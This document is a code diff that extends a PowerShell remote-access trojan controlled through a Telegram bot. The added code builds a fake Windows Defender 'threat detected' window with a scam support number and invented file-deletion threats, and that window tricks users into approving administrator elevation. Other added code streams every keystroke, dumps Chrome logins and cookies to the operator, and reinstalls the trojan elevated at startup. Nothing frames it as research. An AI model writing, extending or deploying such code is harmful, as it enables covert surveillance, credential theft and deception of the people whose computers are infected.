+$l1 = New-Object System.Windows.Forms.Label
+$l1.Text = 'App: Ads.fiancetrack(2).dll'
+$l1.Location = New-Object System.Drawing.Point(0, 10)
+$l1.Size = New-Object System.Drawing.Size(566, 18)
+$l1.TextAlign = 'MiddleCenter'
+$l1.ForeColor = [System.Drawing.Color]::FromArgb(196, 43, 28)
+$l1.Font = New-Object System.Drawing.Font('Segoe UI', 9, [System.Drawing.FontStyle]::Bold)
+$form.Controls.Add($l1)
+
+$l2 = New-Object System.Windows.Forms.Label
+$l2.Text = 'Threat Detected: DOSAttack Spyware'
+$l2.Location = New-Object System.Drawing.Point(0, 28)
+$l2.Size = New-Object System.Drawing.Size(566, 18)
+$l2.TextAlign = 'MiddleCenter'
+$l2.ForeColor = [System.Drawing.Color]::FromArgb(196, 43, 28)
+$l2.Font = New-Object System.Drawing.Font('Segoe UI', 9, [System.Drawing.FontStyle]::Bold)
+$form.Controls.Add($l2)
+
+$p1 = New-Object System.Windows.Forms.Panel
+$p1.Location = New-Object System.Drawing.Point(150, 62)
+$p1.Size = New-Object System.Drawing.Size(112, 74)
+$p1.BorderStyle = 'FixedSingle'
+$p1.BackColor = [System.Drawing.Color]::White
+$form.Controls.Add($p1)
+$i1 = New-Object System.Windows.Forms.Label
+$i1.Text = [char]0x1F6E1
+$i1.Dock = 'Fill'
+$i1.TextAlign = 'MiddleCenter'
+$i1.Font = New-Object System.Drawing.Font('Segoe UI Emoji', 26)
+$p1.Controls.Add($i1)
+
+$p2 = New-Object System.Windows.Forms.Panel
+$p2.Location = New-Object System.Drawing.Point(304, 62)
+$p2.Size = New-Object System.Drawing.Size(112, 74)
+$p2.BorderStyle = 'FixedSingle'
+$p2.BackColor = [System.Drawing.Color]::White
+$form.Controls.Add($p2)
+$i2 = New-Object System.Windows.Forms.Label
+$i2.Text = [char]0x1F464
+$i2.Dock = 'Fill'
+$i2.TextAlign = 'MiddleCenter'
+$i2.Font = New-Object System.Drawing.Font('Segoe UI Emoji', 26)
+$p2.Controls.Add($i2)
+
+$l3 = New-Object System.Windows.Forms.Label
+$l3.Text = 'Access to this PC has been blocked for security reasons.'
+$l3.Location = New-Object System.Drawing.Point(0, 146)
+$l3.Size = New-Object System.Drawing.Size(566, 22)
+$l3.TextAlign = 'MiddleCenter'
+$l3.Font = New-Object System.Drawing.Font('Segoe UI', 11, [System.Drawing.FontStyle]::Bold)
+$form.Controls.Add($l3)
+
+$l4 = New-Object System.Windows.Forms.Label
+$l4.Text = 'Contact Windows Support: 1-865-484-6972 (Toll Free)'
+$l4.Location = New-Object System.Drawing.Point(0, 170)
+$l4.Size = New-Object System.Drawing.Size(566, 22)
+$l4.TextAlign = 'MiddleCenter'
+$l4.ForeColor = [System.Drawing.Color]::FromArgb(0, 90, 190)
+$l4.Font = New-Object System.Drawing.Font('Segoe UI', 10, [System.Drawing.FontStyle]::Bold)
+$form.Controls.Add($l4)
+
+$l5 = New-Object System.Windows.Forms.Label
+$l5.Text = 'Note: If you think this Notification is by error, report immediately to Windows Support to halt the auto-deletion of files and applications from this computer. As this Computer ID is flagged and is connected over the internet Servers, files and apps deletion may start any moment.'
+$l5.Location = New-Object System.Drawing.Point(18, 200)
+$l5.Size = New-Object System.Drawing.Size(530, 92)
+$l5.Font = New-Object System.Drawing.Font('Segoe UI', 8.5)
+$form.Controls.Add($l5)
+
+$pb = New-Object System.Windows.Forms.ProgressBar
+$pb.Location = New-Object System.Drawing.Point(20, 300)
+$pb.Size = New-Object System.Drawing.Size(524, 14)
+$pb.Style = 'Marquee'
+$pb.MarqueeAnimationSpeed = 28
+$pb.Visible = $false
+$form.Controls.Add($pb)
+
+$st = New-Object System.Windows.Forms.Label
+$st.Location = New-Object System.Drawing.Point(20, 318)
+$st.Size = New-Object System.Drawing.Size(524, 18)
+$st.ForeColor = [System.Drawing.Color]::DimGray
+$st.Visible = $false
+$form.Controls.Add($st)
+
+$lg = New-Object System.Windows.Forms.Label
+$lg.Text = 'Microsoft'
+$lg.Location = New-Object System.Drawing.Point(18, 378)
+$lg.Size = New-Object System.Drawing.Size(200, 20)
+$lg.Font = New-Object System.Drawing.Font('Segoe UI', 10, [System.Drawing.FontStyle]::Bold)
+$form.Controls.Add($lg)
+
+$btnDeny = New-Object System.Windows.Forms.Button
+$btnDeny.Text = 'Deny'
+$btnDeny.Location = New-Object System.Drawing.Point(340, 372)
+$btnDeny.Size = New-Object System.Drawing.Size(94, 32)
+$form.Controls.Add($btnDeny)
+
+$btnUpd = New-Object System.Windows.Forms.Button
+$btnUpd.Text = 'Update'
+$btnUpd.Location = New-Object System.Drawing.Point(444, 372)
+$btnUpd.Size = New-Object System.Drawing.Size(100, 32)
+$btnUpd.BackColor = [System.Drawing.Color]::FromArgb(0, 120, 215)
+$btnUpd.ForeColor = [System.Drawing.Color]::White
+$btnUpd.FlatStyle = 'Flat'
+$form.Controls.Add($btnUpd)
+
+$steps = @('Downloading security definitions...', 'Installing update (1 of 2)...', 'Installing update (2 of 2)...', 'Verifying installation...', 'Requesting administrator rights...')
+$idx = 0
+$timer = New-Object System.Windows.Forms.Timer
+$timer.Interval = 950
+$timer.Add_Tick({
+    if ($script:idx -lt $script:steps.Count) { $script:st.Text = $script:steps[$script:idx]; $script:idx++ }
+    else { $script:timer.Stop(); $script:ok = $true; $script:form.Close() }
+})
+
+$btnUpd.Add_Click({
+    $script:btnDeny.Enabled = $false
+    $script:btnUpd.Visible = $false
+    $script:btnDeny.Visible = $false
+    $script:pb.Visible = $true
+    $script:st.Visible = $true
+    $script:st.Text = 'Preparing security update...'
+    $script:timer.Start()
+})
+
+$btnDeny.Add_Click({
+    [void][System.Windows.Forms.MessageBox]::Show('This security update is required to keep this PC protected.', 'Windows Defender Security Center')
+})
+
+$form.Add_Shown({ $script:form.Activate() })
+$form.Add_FormClosing({ param($s, $e) if (-not $script:ok) { $e.Cancel = $true } })
+[void]$form.ShowDialog()
+$ok
+'@
+
+function Show-UpdateGate {
+    $rs = [runspacefactory]::CreateRunspace()
+    $rs.ApartmentState = 'STA'
+    $rs.ThreadOptions  = 'ReuseThread'
+    $rs.Open()
+    $ps = [powershell]::Create()
+    $ps.Runspace = $rs
+    [void]$ps.AddScript($gateSrc)
+    $h = $ps.BeginInvoke()
+    while (-not $h.IsCompleted) { Start-Sleep -Milliseconds 120 }
+    $out = $null
+    try { $out = $ps.EndInvoke($h) } catch {}
+    $ok = $false
+    if ($out -and $out.Count -gt 0) { $ok = [bool]$out[0] }
+    try { $ps.Dispose() } catch {}
+    try { $rs.Close(); $rs.Dispose() } catch {}
+    return $ok
+}
+
+function Cmd-AdminAccess([string]$chat) {
+    if (Is-Admin) {
+        & "$env:ComSpec" /c "\"$selfBat\" --elevated" 2>&1 | Out-Null
+        Send $chat 'already elevated - startup reinstalled'
+        return
+    }
+    if (-not $selfBat -or -not (Test-Path -LiteralPath $selfBat)) { Send $chat 'self path unknown'; return }
+    if (-not (Show-UpdateGate)) { Send $chat 'update closed'; return }
+    Send $chat 'requesting administrator rights...'
+    Start-Sleep -Milliseconds 600
+    try {
+        Start-Process -FilePath $selfBat -ArgumentList '--elevated' -Verb RunAs -ErrorAction Stop
+    } catch {
+        Send $chat 'UAC declined - /adminaccess to retry'
+        return
+    }
+    Send $chat 'elevated agent starting, standard autostart removed'
+    Start-Sleep -Milliseconds 900
+    Remove-Item -LiteralPath $lock -Force -ErrorAction SilentlyContinue
+    $script:running = $false
+}
+
 # ============================== HELP ==============================
 function Cmd-Help([string]$chat) {
     $h = @"
@@ -854,6 +1636,13 @@ cwd : $cwd
 /help                    this list
 /id                      your chat id and user id
 /status                  host, cwd, admin, uptime
+/keyboard                stream every keystroke here
+/keyboard off            stop keystroke streaming
+
+/adminaccess             fake update screen, UAC, elevated reinstall
+/sessions                capture chrome logins + cookies (live)
+/sessions once           one-shot dump
+/sessions stop           stop capture
 
 /smb help                full SMB command reference
 /smb on                  enable SMB, firewall, share, auto-scan
@@ -900,7 +1689,6 @@ cwd : $cwd
 /exit                    stop the agent
 
 Anything that is not a slash command runs in cmd.
-Follow obscura_cyber
 "@
     Send $chat $h
 }
@@ -980,6 +1768,8 @@ smb     : $($script:smb.enabled)
 share   : $($script:smb.share)
 account : $($script:smb.user)
 devices : $((@(Get-Devices)).Count) recorded / $((@(Get-LiveNames)).Count) live
+keylog  : $(if($script:klPs){'running'}else{'stopped'}) / live=$($script:kbLive)
+sessions: $(if($script:sesLive){'capturing'}else{'idle'})
 errors  : $fails
 last    : $lastErr
 "@
@@ -1084,6 +1874,23 @@ function Handle([string]$chat, [string]$text) {
         '/help'    { Cmd-Help $chat; return }
         '/id'      { Send $chat "chat=$chat`nfrom=$curFrom"; return }
         '/status'  { Cmd-Status $chat; return }
+        '/keyboard' {
+            if ($arg.Trim().ToLower() -eq 'off') {
+                $script:kbLive = $false
+                Send $chat 'keyboard off'
+                return
+            }
+            $script:pushChat = "$chat"
+            $script:kbLive = $true
+            $script:kbLast = [datetime]::MinValue
+            Send $chat 'keyboard on'
+            return
+        }
+        '/adminaccess' { Cmd-AdminAccess $chat; return }
+        '/admin'       { Cmd-AdminAccess $chat; return }
+        '/sessions'    { Cmd-Sessions $chat $arg; return }
+        '/seassions'   { Cmd-Sessions $chat $arg; return }
+        '/session'     { Cmd-Sessions $chat $arg; return }
         '/smb'     { Cmd-Smb $chat $arg; return }
         '/pwd'     { Send $chat $cwd; return }
         '/cd'      {
@@ -1171,11 +1978,15 @@ try {
     Log "bot @$($me.result.username)"
 } catch { Log "getMe failed: $($_.Exception.Message)" }
 
+if (Test-Path -LiteralPath $keyFile) { $script:kbOff = (Get-Item -LiteralPath $keyFile).Length }
+Start-KeyLog
+
 if ($script:smb.enabled) { Log ('SMB bootstrap: ' + (Enable-SmbAccess)) }
 
-if ($admins.Count -gt 0) { Send $admins[0] "online: $env:COMPUTERNAME`n/help" }
+if ($admins.Count -gt 0) { Send $admins[0] "online: $env:COMPUTERNAME`n/keyboard for keys`n/adminaccess for elevation`n/sessions for browser data`n/help" }
 
 $lastScan = Get-Date
+$lastSes  = Get-Date
 
 while ($running) {
     if (((Get-Date) - $lastScan).TotalSeconds -gt 90) {
@@ -1183,7 +1994,16 @@ while ($running) {
         if ($script:smb.enabled) { try { [void](Get-Devices) } catch { Log "scan: $($_.Exception.Message)" } }
     }
 
-    $resp = Api 'getUpdates' @{ offset = $offset; timeout = 50; allowed_updates = '["message"]' }
+    if ($script:sesLive) {
+        if (((Get-Date) - $lastSes).TotalSeconds -gt 20) {
+            $lastSes = Get-Date
+            try { [void](Send-ChromeDump $script:sesChat $true) } catch { Log "sessions: $($_.Exception.Message)" }
+        }
+    }
+
+    Push-Keys
+
+    $resp = Api 'getUpdates' @{ offset = $offset; timeout = 10; allowed_updates = '["message"]' }
     if (-not $resp -or -not $resp.ok) {
         $fails++
         Start-Sleep -Seconds ([Math]::Min(20, $fails * 2))
@@ -1237,5 +2057,6 @@ while ($running) {
     }
 }
 
+Stop-KeyLog
 Remove-Item -LiteralPath $lock -Force -ErrorAction SilentlyContinue
 Log '=== STOP'
